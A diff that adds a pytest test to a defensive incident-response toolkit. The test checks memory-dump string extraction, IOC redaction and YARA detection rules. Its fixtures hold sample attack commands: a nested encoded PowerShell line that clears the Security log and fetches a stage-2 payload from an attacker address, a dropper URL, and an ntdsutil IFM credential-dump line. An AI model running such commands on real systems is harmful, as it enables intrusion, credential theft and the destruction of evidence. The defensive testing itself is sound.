@@ -435,3 +435,64 @@ def test_privacy_prose_json_linux_home_ipv6_defang_and_credential_hardening(monk
     assert full_res["credential_hardening"]["status"] == "hardened"
 
 
+def test_nested_ps_decode_embedded_iocs_invalid_regex_privacy_and_yara_wmi_audit_rules(tmp_path):
+    import base64
+    from blue_team_defense.tools._privacy import sanitize_ioc_text
+    from blue_team_defense.tools.yara_rule_scanner import execute_yara_rule_scanner
+
+    # Nested PowerShell -EncodedCommand (stage 1 -> stage 2) with public IP & LOLBin indicator
+    inner_cmd = "wevtutil.exe cl Security; Invoke-RestMethod http://198.51.100.77:8443/stage2"
+    inner_b64 = base64.b64encode(inner_cmd.encode("utf-16-le")).decode("ascii")
+    outer_cmd = f"powershell -nop -enc {inner_b64}"
+    outer_b64 = base64.b64encode(outer_cmd.encode("utf-16-le")).decode("ascii")
+
+    dump = tmp_path / "nested_mem.bin"
+    dump.write_bytes(
+        b"\x00\x00"
+        + f"cmd /c powershell -e {outer_b64}\x00".encode("ascii")
+        + b"C2=https://203.0.113.44/dropper.ps1\x000.0.0.0\x00"
+    )
+
+    mem_res = execute_memory_dump_string_extractor(str(dump))
+    assert mem_res["status"] == "success"
+    decoded_list = mem_res["indicators"]["decoded_ps_commands"]
+    assert decoded_list and "wevtutil.exe cl Security" in decoded_list[0]
+    assert " | " in decoded_list[0]
+    assert "198.51.100.77" not in decoded_list[0]
+    assert "[REDACTED-IP]" in decoded_list[0]
+    assert any("hxxps://" not in u and "[REDACTED-IP]" in u for u in mem_res["indicators"]["urls_found"])
+    assert "[REDACTED-IP]" in mem_res["indicators"]["ips_found"]
+    assert "0.0.0.0" in mem_res["indicators"]["ips_found"]
+    assert any("wevtutil" in item.lower() for item in mem_res["indicators"]["suspicious_indicators"])
+
+    # Invalid filter_regex returns clean error instead of raising re.error
+    bad_rx = execute_memory_dump_string_extractor(str(dump), filter_regex="[unclosed")
+    assert bad_rx["status"] == "error"
+
+    # Missing path sanitizes user directory in error message
+    missing = execute_memory_dump_string_extractor("C:\\Users\\abdelrahman\\secret\\missing.dmp")
+    assert missing["status"] == "error"
+    assert "abdelrahman" not in missing["message"]
+    assert "[REDACTED-USER]" in missing["message"]
+
+    # New CLI --flag whitespace & secret_key privacy rules
+    priv_txt = sanitize_ioc_text("--secret-key sKey_9911 --refresh-token rTok_7788 sk-proj-short12345678 gsk_abcd1234567890")
+    assert priv_txt == sanitize_ioc_text(priv_txt)
+    for leaked in ("sKey_9911", "rTok_7788", "sk-proj-short12345678", "gsk_abcd1234567890"):
+        assert leaked not in priv_txt
+
+    # New YARA rules for WMI persistence, ntdsutil IFM, and short/new provider API keys
+    script_dir = tmp_path / "yara_samples"
+    script_dir.mkdir()
+    (script_dir / "triage.ps1").write_text(
+        "ntdsutil 'ac i ntds' ifm; CommandLineEventConsumer; wevtutil cl System; gsk_abcd1234567890",
+        encoding="utf-8",
+    )
+    yara_res = execute_yara_rule_scanner(str(script_dir), include_info=False)
+    ids = {m["signature_id"]: m for m in yara_res["flagged_files"][0]["matches"]}
+    assert "SUSP_LSASS_CREDENTIAL_DUMP" in ids
+    assert "SUSP_WMI_AUDIT_TAMPER" in ids
+    assert "SUSP_EXPOSED_API_SECRET" in ids
+    assert ids["SUSP_EXPOSED_API_SECRET"]["snippet"] == "[REDACTED-SECRET]"
+
+
